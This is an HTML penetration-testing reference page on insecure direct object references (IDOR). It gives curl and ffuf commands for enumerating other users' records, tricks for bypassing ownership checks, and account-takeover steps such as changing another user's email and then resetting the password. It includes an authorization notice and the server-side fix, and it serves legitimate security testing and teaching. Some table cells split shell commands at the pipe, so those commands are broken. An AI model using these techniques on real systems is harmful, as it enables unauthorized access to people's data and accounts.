@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Insecure direct object references — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">ID<span>OR</span></div>
+  <span class="tag">IDOR reference · by what the reference looks like</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Insecure direct object references — Reference</h1>
+    <div class="sub">The application knows who you are. It forgets to ask whether the thing is yours</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>insecure direct object references</strong> (IDOR, or broken object level authorization in an API). It is organised by what you see: a number, a name, a hash, a refusal. Use only on systems you are authorized to test, and with two accounts of your own whenever you can: <code>A</code> is yours, <code>B</code> is the account whose data you ask for.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Use every feature once as A, with a proxy open. Write down every value that names a record:</span><span class="ln">   in the path, the query string, the body, a hidden field, a cookie, a header, a JSON key.</span><span class="ln">2. For each one, ask for B's value with A's session. Compare with A's own answer.</span><span class="ln">3. Repeat for every action on the same record: view, print, export, edit, delete, share.</span><span class="ln">4. Refused? Ask in another way before giving up: twice, written differently, by another route.</span><span class="ln">5. Nothing visible changed? Look from B's side, or on the other pages that show that record.</span></code></pre>
+<pre><code><span class="ln">B='http://TARGET'; X=(-b 'session=COOKIE_OF_A')</span><span class="ln">curl -s "${X[@]}" "$B/invoices/1043" -o mine.html -w '%{http_code} %{size_download}\n'</span><span class="ln">curl -s "${X[@]}" "$B/invoices/1042" -o theirs.html -w '%{http_code} %{size_download}\n'</span></code></pre>
+<h1 id="what-the-answer-means">What the answer means</h1>
+<table>
+<thead><tr><th>With B's reference you get</th><th>It means</th><th>Next</th></tr></thead>
+<tbody>
+<tr><td><strong>200</strong> and B's data</td><td>IDOR</td><td>Sweep the whole range</td></tr>
+<tr><td><strong>200</strong> and your own data</td><td>That parameter is ignored: the session decides</td><td>Find where else the reference travels</td></tr>
+<tr><td><strong>200</strong> and the same "Saved" as always</td><td>You cannot tell from here</td><td>Check from B's side, or on another page</td></tr>
+<tr><td><strong>200</strong> and an empty list</td><td>Filtered by owner, or it does not exist</td><td>Compare with an impossible value</td></tr>
+<tr><td><strong>403</strong> for B's, <strong>404</strong> for an impossible one</td><td>The owner is checked, and you now know which records exist</td><td>Another action, another spelling, another route</td></tr>
+<tr><td><strong>404</strong> for both</td><td>Checked, and hidden as well</td><td>The same, with less hope</td></tr>
+<tr><td><strong>302</strong> to the login page</td><td>Your session is gone</td><td>Sign in again</td></tr>
+<tr><td><strong>500</strong></td><td>Your value reached a query or a parser</td><td>Look for an injection in that same parameter</td></tr>
+</tbody>
+</table>
+<h1 id="finding-the-reference">Finding the reference</h1>
+<h2 id="a-number">A number</h2>
+<p>The classic. Numbers that go up by one belong to everybody who came before you.</p>
+<pre><code><span class="ln">/invoices/1043          /order?id=1043          /api/users/27/orders</span></code></pre>
+<pre><code><span class="ln">for n in $(seq 1001 1043); do</span><span class="ln">  curl -s "${X[@]}" "$B/invoices/$n" | grep -o 'FLAG{[^}]*}\|Client&lt;/dt&gt;&lt;dd&gt;[^&lt;]*'</span><span class="ln">done</span></code></pre>
+<pre><code><span class="ln">ffuf -u "$B/invoices/FUZZ" -b 'session=COOKIE' -w &lt;(seq 1001 1043) -mc 200 -fs SIZE_OF_A_REFUSAL</span></code></pre>
+<p>Your own number tells you how many there are. Register twice and compare: two accounts created one after the other get neighbouring numbers.</p>
+<h2 id="a-name-or-a-file">A name or a file</h2>
+<pre><code><span class="ln">/files/PP-2026-0164.txt        /download?file=invoice_27_2026-03.pdf        /profile?user=marta</span></code></pre>
+<p>Take the name apart: a prefix, a year, a counter, a client number, a date. Change one part at a time. Zero padding matters: <code>seq -w 1 164</code> prints <code>001</code> to <code>164</code>, <code>printf '%04d' 93</code> prints <code>0093</code>.</p>
+<pre><code><span class="ln">for n in $(seq -w 1 164); do curl -s "${X[@]}" "$B/certificates/PP-2026-0$n.txt" | grep -l . ; done</span></code></pre>
+<h2 id="encoded-or-hashed">Encoded or hashed</h2>
+<table>
+<thead><tr><th>Looks like</th><th>Probably</th><th>Check</th></tr></thead>
+<tbody>
+<tr><td><code>MTA0Mw==</code>, <code>eyJwZXQiOjMxfQ==</code></td><td>base64</td><td>`printf %s 'eyJwZXQiOjMxfQ==' \</td><td>base64 -d`</td></tr>
+<tr><td><code>31303433</code></td><td>hexadecimal</td><td>`printf %s 31303433 \</td><td>xxd -r -p`</td></tr>
+<tr><td>32 hex characters</td><td>MD5</td><td>`printf %s 1043 \</td><td>md5sum`</td></tr>
+<tr><td>40 hex characters</td><td>SHA-1</td><td>`printf %s 1043 \</td><td>sha1sum`</td></tr>
+<tr><td>64 hex characters</td><td>SHA-256</td><td>`printf %s 1043 \</td><td>sha256sum`</td></tr>
+</tbody>
+</table>
+<p>A hash is not a secret when what goes in is a small number. If the page shows the record's number anywhere, hash that number and compare. Also try the number followed by a newline (<code>echo 1043</code>), the base64 of the number, and your username or email.</p>
+<pre><code><span class="ln">ref() { printf %s "$1" | md5sum | cut -d' ' -f1; }</span><span class="ln">for n in $(seq 1 58); do curl -s "${X[@]}" "$B/results/view?ref=$(ref $n)" | grep -o 'FLAG{[^}]*}'; done</span></code></pre>
+<h2 id="not-in-the-url">Not in the URL</h2>
+<p>When changing the number in the address gives you your own data back, the application reads the reference somewhere else. Look in:</p>
+<pre><code><span class="ln">cookies        Cookie: pp_pet=eyJwZXQiOjMxfQ%3D%3D          (%3D is =)</span><span class="ln">hidden fields  &lt;input type="hidden" name="client_id" value="27"&gt;</span><span class="ln">the body       {"owner": 27, "text": "..."}</span><span class="ln">headers        X-User-Id: 27        X-Tenant: 3</span></code></pre>
+<pre><code><span class="ln">curl -s -b "session=COOKIE; pp_pet=$(printf '{"pet":7}' | base64)" "$B/home"</span></code></pre>
+<p>A value that was checked when it was written (when you picked from a list of your own things) is often trusted when it is read back.</p>
+<h2 id="unguessable">An identifier nobody could guess</h2>
+<table>
+<thead><tr><th>Looks like</th><th>Is</th><th>Can it be guessed?</th></tr></thead>
+<tbody>
+<tr><td><code>xxxxxxxx-xxxx-1xxx-…</code></td><td>UUID version 1: time and machine</td><td>Yes, with one of yours made just before and one just after</td></tr>
+<tr><td><code>xxxxxxxx-xxxx-4xxx-…</code></td><td>UUID version 4: random</td><td>No. Find where it leaks</td></tr>
+<tr><td><code>xxxxxxxx-xxxx-7xxx-…</code>, a ULID</td><td>time, then random</td><td>No, but it tells you when it was made</td></tr>
+<tr><td><code>507f1f77bcf86cd799439011</code></td><td>MongoDB ObjectId: time, process, counter</td><td>Nearly: the counter goes up by one</td></tr>
+<tr><td><code>6b2c74343a1f3</code></td><td>PHP <code>uniqid()</code>: the time</td><td>Yes</td></tr>
+</tbody>
+</table>
+<p>Random identifiers are not access control. They get printed: in the page of a comment or a review, in an avatar address, in a search or autocomplete answer, in public JSON that carries more fields than the page shows, in emails, in the answer to "create".</p>
+<pre><code><span class="ln">curl -s "$B/api/v2/spotlight"                      # public, and it names the winner's card</span><span class="ln">curl -s "${X[@]}" "$B/api/v2/cards/UUID_FROM_ABOVE"</span></code></pre>
+<h1 id="when-it-says-no">When it says no</h1>
+<h2 id="another-action">The same object, another action</h2>
+<p>Every action is its own piece of code with its own check, or without one.</p>
+<pre><code><span class="ln">/prescriptions/5023            403</span><span class="ln">/prescriptions/5023/print      ?        /prescriptions/5023.json    /prescriptions/5023/export</span><span class="ln">/prescriptions/5023/pdf        ?        /api/v1/prescriptions/5023  POST /prescriptions/5023/email</span></code></pre>
+<p>Use the 403 and 404 answers of the page that does check to list the records that exist, then try the other actions only on those.</p>
+<h2 id="two-identifiers">Two identifiers at once</h2>
+<p>If the program that checks and the program that fetches are not the same, give each its own value.</p>
+<pre><code><span class="ln">/api/statement?client=MINE&amp;client=THEIRS         first for one, last for the other</span><span class="ln">/api/statement?client=MINE   with body client=THEIRS</span><span class="ln">/api/users/MINE/orders/THEIRS                    only the first number is checked</span><span class="ln">/api/orders?ids=MINE,THEIRS                      only the first, or "any of them is mine"</span><span class="ln">{"client": MINE, "client": THEIRS}               duplicate JSON keys</span></code></pre>
+<table>
+<thead><tr><th>Reads a repeated parameter as</th><th>Who</th></tr></thead>
+<tbody>
+<tr><td>the last one</td><td>PHP, Ruby on Rails, Django</td></tr>
+<tr><td>the first one</td><td>Java servlets, Flask, Go, most hand-written parsers</td></tr>
+<tr><td>all of them</td><td>ASP.NET (joined with commas), Express (as a list)</td></tr>
+</tbody>
+</table>
+<h2 id="written-another-way">The same number, written another way</h2>
+<p>Works when the check compares text, or when it looks the record up, finds nothing and lets you through, while the code that fetches converts what you sent to a number.</p>
+<pre><code><span class="ln">233x   233abc   233-x   0233   +233 (%2b233)   233.0   2.33e2   0xe9   " 233" (%20233)   233%00</span></code></pre>
+<table>
+<thead><tr><th>Spelling</th><th>Read as 233 by</th></tr></thead>
+<tbody>
+<tr><td><code>233abc</code>, <code>233x</code></td><td>PHP <code>(int)</code>, JavaScript <code>parseInt</code>, MySQL and MariaDB</td></tr>
+<tr><td><code>0233</code>, <code>+233</code></td><td>almost everything</td></tr>
+<tr><td><code>233.0</code>, <code>2.33e2</code></td><td>PHP, JavaScript <code>Number</code>, MySQL, SQLite</td></tr>
+<tr><td><code>0xe9</code></td><td>JavaScript, Spring</td></tr>
+</tbody>
+</table>
+<h2 id="another-route">Another route to the same object</h2>
+<pre><code><span class="ln">/api/v1/…  instead of  /api/v2/…        the old version missed the fix</span><span class="ln">/visits/233.json   ?format=json          another renderer</span><span class="ln">/search?q=   /export   /feed   the PDF   another page prints the same record</span><span class="ln">/uploads/233.pdf                         the web server serves files and knows nothing of owners</span></code></pre>
+<h1 id="writing-and-second-order">Writing and second order</h1>
+<h2 id="writing">Changing what belongs to somebody else</h2>
+<p>Reading is usually better guarded than writing. Look at every form that saves, shares or deletes, and at the number it carries.</p>
+<pre><code><span class="ln">curl -s "${X[@]}" "$B/pets/12/sitters" -d 'username=A'        # add yourself to B's record</span><span class="ln">curl -s "${X[@]}" "$B/profile/edit" -d 'id=B&amp;email=a@lab.test' # then "forgot my password" for B</span></code></pre>
+<table>
+<thead><tr><th>Change</th><th>Gives you</th></tr></thead>
+<tbody>
+<tr><td><code>email</code></td><td>B's new password, through "forgot my password"</td></tr>
+<tr><td><code>password</code> (drop <code>old_password</code> if it is asked for)</td><td>The account</td></tr>
+<tr><td>membership: sitters, collaborators, sharing</td><td>Legitimate access to the record from then on</td></tr>
+<tr><td><code>role</code>, <code>is_admin</code></td><td>A role</td></tr>
+<tr><td><code>owner_id</code> of a record of yours</td><td>The reverse: you hand B something of yours</td></tr>
+</tbody>
+</table>
+<p>Writes change real data. Test them against your own second account first.</p>
+<h2 id="second-order">Second order</h2>
+<p>Sometimes nothing shows you B's record directly, but you can make one of <strong>your</strong> records point at it, and another page follows the pointer.</p>
+<pre><code><span class="ln">1. POST /billing/use   profile_id=B's      -&gt; "Saved". Your account now references B's profile.</span><span class="ln">2. GET  /invoices/MINE/print               -&gt; the invoice is made out to that profile. All of it.</span></code></pre>
+<p>Where to look for the second page: the invoice or the PDF, the confirmation email, the export, the summary shown to somebody else. The write is the bug, the read is where it shows.</p>
+<h1 id="reporting-it">Reporting it</h1>
+<ul>
+<li>State both accounts, the request, and what came back. One record proves it: do not download a</li>
+</ul>
+<p>whole table to make the point.</p>
+<ul>
+<li>Say what the reference was and where it travelled, and which action lacked the check.</li>
+<li>The fix is always the same: on the server, on every action, compare the owner of the record</li>
+</ul>
+<p>with the session, and scope the query (<code>WHERE id = ? AND client_id = ?</code>). Random identifiers, hashes and hidden fields are not a fix.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
